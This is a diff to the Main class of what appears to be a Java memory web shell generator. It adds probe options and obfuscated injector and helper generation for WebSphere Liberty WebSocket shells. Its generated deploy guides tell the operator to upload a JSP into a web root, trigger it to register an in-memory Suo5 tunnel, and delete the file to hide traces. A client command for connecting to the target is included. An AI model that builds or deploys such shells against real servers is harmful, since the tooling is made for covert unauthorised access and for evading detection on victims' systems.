@@ -10,10 +10,20 @@ import com.reajason.javaweb.memshell.config.InjectorConfig;
 import com.reajason.javaweb.memshell.config.ObfuscationConfig;
 import com.reajason.javaweb.memshell.config.ObfuscationScope;
 import com.reajason.javaweb.memshell.config.ShellConfig;
+import com.reajason.javaweb.memshell.generator.InjectorGenerator;
+import com.reajason.javaweb.memshell.obfuscation.ClassObfuscation;
+import com.reajason.javaweb.memshell.obfuscation.MethodContracts;
+import com.reajason.javaweb.memshell.obfuscation.ObfuscationInfo;
+import com.reajason.javaweb.memshell.obfuscation.ObfuscationTarget;
+import com.reajason.javaweb.memshell.server.AbstractServer;
 import com.reajason.javaweb.packer.JarPacker;
 import com.reajason.javaweb.packer.Packer;
 import com.reajason.javaweb.packer.PackerCategory;
 import com.reajason.javaweb.packer.Packers;
+import com.reajason.javaweb.probe.ProbeContent;
+import com.reajason.javaweb.probe.ProbeMethod;
+import com.reajason.javaweb.probe.config.ProbeConfig;
+import com.reajason.javaweb.probe.generator.response.ResponseGenerator;
 
 import java.io.ByteArrayOutputStream;
 import java.io.InputStream;
@@ -22,15 +32,20 @@ import java.security.MessageDigest;
 import java.util.Base64;
 import java.util.ArrayList;
 import java.util.Collections;
+import java.util.LinkedHashMap;
 import java.util.List;
 import java.util.Map;
 import java.util.Locale;
+import java.util.regex.Pattern;
 
 public class Main {
 
     private static final String SCHEMA_VERSION = "noone.javagen.v1";
     private static final String CONNECTOR_RESOURCE = "/META-INF/noone/NoOneConnector.class";
     private static final String CONNECTOR_SHA256_RESOURCE = "/META-INF/noone/connector.sha256";
+    private static final String PROBE_METHOD_RESPONSE_BODY = "ResponseBody";
+    private static final String PROBE_METHOD_RESPONSE_HEADER = "ResponseHeader";
+    private static final Pattern PROBE_HEADER_NAME_PATTERN = Pattern.compile("[!#$%&'*+.^_`|~0-9A-Za-z-]+");
     private static final Gson GSON = new GsonBuilder().disableHtmlEscaping().create();
 
     public static void main(String[] args) {
@@ -187,6 +202,10 @@ public class Main {
                 .debug(debug)
                 .byPassJavaModule(bypassJavaModule)
                 .lambdaSuffix(lambdaSuffix);
+        ProbeConfig probeConfig = buildProbeConfig(req);
+        if (probeConfig != null) {
+            shellBuilder.probe(probeConfig);
+        }
         if (req.obfuscation != null && req.obfuscation.enabled
                 && (packerImplementation == null || !packerImplementation.transportedAsSpelExpression())) {
             Map<String, Object> obfuscationOptions = new java.util.LinkedHashMap<>();
@@ -279,18 +298,7 @@ public class Main {
         if ("websphere".equals(server.toLowerCase(Locale.ROOT))
                 && req.serverVersion != null && req.serverVersion.toLowerCase(Locale.ROOT).contains("liberty")
                 && (ShellType.RAW_WEBSOCKET.equals(componentType) || ShellType.JAKARTA_RAW_WEBSOCKET.equals(componentType))) {
-            byte[] helper = LibertyRawWsHelperGenerator.getBytes(
-                    result.getShellClassName() + "$RawWsHelper", config);
-            result.getInjectorConfig().setHelperClassBytes(helper);
-            result.setHelperBytes(helper);
-            byte[] injector = new com.reajason.javaweb.memshell.generator.InjectorGenerator(
-                    result.getShellConfig(), result.getInjectorConfig()).generate();
-            result.setInjectorBytes(injector);
-            result.setInjectorSize(injector.length);
-            result.setInjectorBytesBase64Str(Base64.getEncoder().encodeToString(injector));
-            result.setHelperClassName(result.getShellClassName() + "$RawWsHelper");
-            result.setHelperSize(helper.length);
-            result.setHelperBytesBase64Str(Base64.getEncoder().encodeToString(helper));
+            applyLibertyRawWsHelper(result);
         }
 
         CliResponse resp = new CliResponse();
@@ -299,12 +307,95 @@ public class Main {
             resp.trafficProfileId = valueOrEmpty(req.trafficProfile.id);
             resp.trafficProfileHash = valueOrEmpty(req.trafficProfile.hash);
         }
+        resp.probe = buildProbeResult(result);
 
         resp.artifacts.add(buildArtifact(result, packer));
 
         resp.deployGuide = buildDeployGuide(req, componentType, targetJdk, packer, urlPattern, trafficMode, trafficName, trafficValue, result);
         resp.rollbackGuide = buildRollbackGuide(req, componentType, packer, result);
         return resp;
+    }
+
+    private static void applyLibertyRawWsHelper(MemShellResult result) throws Exception {
+        ShellConfig shellConfig = result.getShellConfig();
+        InjectorConfig injectorConfig = result.getInjectorConfig();
+        ProbeConfig probeConfig = shellConfig.getProbe();
+        boolean probeEnabled = probeConfig != null;
+        String injectorClassName = injectorConfig.getInjectorClassName();
+        if (probeEnabled) {
+            String wrapperSuffix = "Wrapper";
+            if (injectorClassName == null || !injectorClassName.endsWith(wrapperSuffix)) {
+                throw new IllegalStateException("probe wrapper injector class name is missing Wrapper suffix");
+            }
+            injectorClassName = injectorClassName.substring(0, injectorClassName.length() - wrapperSuffix.length());
+        }
+        String helperClassName = result.getShellClassName() + "$RawWsHelper";
+        byte[] helperBytes = LibertyRawWsHelperGenerator.getBytes(helperClassName, shellConfig);
+        boolean obfuscationEnabled = shellConfig.isObfuscationEnabled();
+        ObfuscationScope scope = shellConfig.getObfuscationScope();
+        if (obfuscationEnabled && scope.includesMemshell() && scope.includesHelperAndWrapper()) {
+            Map<String, byte[]> helperRelatedClasses = Collections.singletonMap("shell", result.getShellBytes());
+            helperBytes = ClassObfuscation.obfuscate(
+                    helperBytes, helperClassName, shellConfig.getTargetJreVersion(),
+                    ObfuscationTarget.HELPER, shellConfig.getObfuscation(),
+                    MethodContracts.RAW_WEBSOCKET_HELPER_CONTRACTS, helperRelatedClasses, true);
+        }
+        injectorConfig.setHelperClassBytes(helperBytes);
+        injectorConfig.setInjectorClassName(injectorClassName);
+        InjectorGenerator injectorGenerator = new InjectorGenerator(shellConfig, injectorConfig);
+        byte[] injectorBytes = injectorGenerator.generate();
+        Map<String, byte[]> innerClassBytes = injectorGenerator.getInnerClassBytes();
+        if (obfuscationEnabled && scope.includesInjector()) {
+            AbstractServer server = new MemShellGenerator().getServer(shellConfig.getServer());
+            ObfuscationInfo obfuscationInfo = result.getObfuscationInfo();
+            if (obfuscationInfo != null) {
+                obfuscationInfo.setOriginalInjectorSize(injectorBytes.length);
+            }
+            byte[] originalInjectorBytes = injectorBytes;
+            Map<String, byte[]> originalInnerClassBytes = new LinkedHashMap<>(innerClassBytes);
+            Map<String, byte[]> relatedClasses = new LinkedHashMap<>(originalInnerClassBytes);
+            relatedClasses.put("helper", helperBytes);
+            injectorBytes = ClassObfuscation.obfuscate(
+                    injectorBytes, injectorClassName, shellConfig.getTargetJreVersion(),
+                    ObfuscationTarget.INJECTOR, shellConfig.getObfuscation(),
+                    server.getInjectorMethodContracts(shellConfig.getShellType()), relatedClasses, probeEnabled);
+            if (obfuscationInfo != null) {
+                obfuscationInfo.setObfuscatedInjectorSize(injectorBytes.length);
+            }
+            Map<String, byte[]> obfuscatedInnerClassBytes = new LinkedHashMap<>();
+            for (Map.Entry<String, byte[]> entry : originalInnerClassBytes.entrySet()) {
+                Map<String, byte[]> companionRelatedClasses = new LinkedHashMap<>(originalInnerClassBytes);
+                companionRelatedClasses.remove(entry.getKey());
+                companionRelatedClasses.put("injector", originalInjectorBytes);
+                companionRelatedClasses.put("helper", helperBytes);
+                byte[] companionBytes = ClassObfuscation.obfuscate(
+                        entry.getValue(), entry.getKey(), shellConfig.getTargetJreVersion(),
+                        ObfuscationTarget.INJECTOR, shellConfig.getObfuscation(),
+                        MethodContracts.CONSERVATIVE, companionRelatedClasses, false);
+                obfuscatedInnerClassBytes.put(entry.getKey(), companionBytes);
+            }
+            innerClassBytes = obfuscatedInnerClassBytes;
+        }
+        if (probeEnabled) {
+            injectorBytes = ResponseGenerator.wrapBytecode(
+                    probeConfig, shellConfig.getServer(), injectorClassName + "Wrapper", injectorBytes);
+            injectorConfig.setInjectorClassName(probeConfig.getShellClassName());
+            if (obfuscationEnabled && scope.includesHelperAndWrapper()) {
+                injectorBytes = ClassObfuscation.obfuscate(
+                        injectorBytes, injectorConfig.getInjectorClassName(), shellConfig.getTargetJreVersion(),
+                        ObfuscationTarget.PROBE, shellConfig.getObfuscation(),
+                        MethodContracts.PROBE_COMMON, Collections.<String, byte[]>emptyMap(), false);
+            }
+        }
+        result.setHelperClassName(helperClassName);
+        result.setHelperBytes(helperBytes);
+        result.setHelperSize(helperBytes.length);
+        result.setHelperBytesBase64Str(Base64.getEncoder().encodeToString(helperBytes));
+        result.setInjectorClassName(injectorConfig.getInjectorClassName());
+        result.setInjectorBytes(injectorBytes);
+        result.setInjectorInnerClassBytes(innerClassBytes);
+        result.setInjectorSize(injectorBytes.length);
+        result.setInjectorBytesBase64Str(Base64.getEncoder().encodeToString(injectorBytes));
     }
 
     public static PackerCatalogResponse packerCatalog() {
@@ -590,6 +681,10 @@ public class Main {
                 .debug(debug)
                 .byPassJavaModule(bypassJavaModule)
                 .lambdaSuffix(lambdaSuffix);
+        ProbeConfig probeConfig = buildProbeConfig(req);
+        if (probeConfig != null) {
+            shellBuilder.probe(probeConfig);
+        }
         if (req.obfuscation != null && req.obfuscation.enabled
                 && (packerImplementation == null || !packerImplementation.transportedAsSpelExpression())) {
             Map<String, Object> obfuscationOptions = new java.util.LinkedHashMap<>();
@@ -624,6 +719,7 @@ public class Main {
         }
         CliResponse resp = new CliResponse();
         resp.connectorSha256 = connectorSha;
+        resp.probe = buildProbeResult(result);
         resp.artifacts.add(buildArtifact(result, packer));
         resp.deployGuide = buildSuo5DeployGuide(req, componentType, targetJdk, packer, urlPattern, actualHeaderName, actualHeaderValue, result);
         resp.rollbackGuide = buildRollbackGuide(req, componentType, packer, result);
@@ -654,6 +750,7 @@ public class Main {
         } else {
             sb.append("Client: ./suo5 -t http://<target-url> -H \"").append(headerName).append(": ").append(headerValue).append("\"\n");
         }
+        appendProbeGuideLine(sb, result);
         if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
             sb.append("Deploy: Upload the generated ").append(packer.contains("JSPX") ? ".jspx" : ".jsp")
                     .append(" into the web root and request it once via HTTP GET to register the in-memory Suo5 component, then remove the file from disk.");
@@ -1079,6 +1176,75 @@ public class Main {
         if (req.serverVersion != null && req.serverVersion.length() > 128) {
             throw new IllegalArgumentException("server_version is too long");
         }
+        validateProbeOptions(req);
+    }
+
+    private static void validateProbeOptions(CliRequest req) {
+        if (req.probe == null || !req.probe.enabled) {
+            return;
+        }
+        String container = canonicalContainer(req.container);
+        String component = canonicalComponent(valueOrEmpty(req.component));
+        if ("spring_webflux".equals(container) || "xxljob".equals(container) || component.contains("agent")) {
+            throw new IllegalArgumentException("unsupported_combination probe unsupported for container="
+                    + container + " component=" + component);
+        }
+        String method = valueOrDefault(req.probe.method, PROBE_METHOD_RESPONSE_BODY);
+        if (!PROBE_METHOD_RESPONSE_BODY.equals(method) && !PROBE_METHOD_RESPONSE_HEADER.equals(method)) {
+            throw new IllegalArgumentException("invalid probe.method: must be ResponseBody or ResponseHeader");
+        }
+        if (PROBE_METHOD_RESPONSE_HEADER.equals(method)) {
+            String headerName = valueOrEmpty(req.probe.respHeaderName).trim();
+            if (!headerName.isEmpty() && !PROBE_HEADER_NAME_PATTERN.matcher(headerName).matches()) {
+                throw new IllegalArgumentException("invalid probe.resp_header_name: must be an HTTP header token");
+            }
+        }
+    }
+
+    private static ProbeConfig buildProbeConfig(CliRequest req) {
+        if (req.probe == null || !req.probe.enabled) {
+            return null;
+        }
+        ProbeMethod method = ProbeMethod.valueOf(valueOrDefault(req.probe.method, PROBE_METHOD_RESPONSE_BODY));
+        ProbeConfig.ProbeConfigBuilder builder = ProbeConfig.builder()
+                .probeMethod(method)
+                .probeContent(ProbeContent.Bytecode);
+        if (method == ProbeMethod.ResponseHeader) {
+            String headerName = valueOrEmpty(req.probe.respHeaderName).trim();
+            if (!headerName.isEmpty()) {
+                builder.respHeaderName(headerName);
+            }
+        }
+        return builder.build();
+    }
+
+    private static CliResponse.ProbeResult buildProbeResult(MemShellResult result) {
+        ProbeConfig probe = result.getShellConfig().getProbe();
+        if (probe == null) {
+            return null;
+        }
+        ProbeMethod method = probe.getProbeMethod() == null ? ProbeMethod.ResponseBody : probe.getProbeMethod();
+        CliResponse.ProbeResult probeResult = new CliResponse.ProbeResult();
+        probeResult.enabled = true;
+        probeResult.method = method.name();
+        if (method == ProbeMethod.ResponseHeader) {
+            probeResult.respHeaderName = probe.getRespHeaderName();
+        }
+        return probeResult;
+    }
+
+    private static void appendProbeGuideLine(StringBuilder sb, MemShellResult result) {
+        ProbeConfig probe = result.getShellConfig().getProbe();
+        if (probe == null) {
+            return;
+        }
+        ProbeMethod method = probe.getProbeMethod() == null ? ProbeMethod.ResponseBody : probe.getProbeMethod();
+        if (method == ProbeMethod.ResponseHeader) {
+            sb.append("Probe Mode: ResponseHeader (Header: ")
+                    .append(valueOrEmpty(probe.getRespHeaderName())).append(")\n");
+        } else {
+            sb.append("Probe Mode: ").append(method.name()).append("\n");
+        }
     }
 
     private static void validateTrafficProfile(CliRequest.TrafficProfile profile, String component, CliRequest.TrafficMatch legacyMatch) {
@@ -1288,6 +1454,7 @@ public class Main {
         } else {
             sb.append("Traffic Gate: none\n");
         }
+        appendProbeGuideLine(sb, result);
         if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
             sb.append("Deploy: Upload the generated ")
                     .append(packer.contains("JSPX") ? ".jspx" : ".jsp")
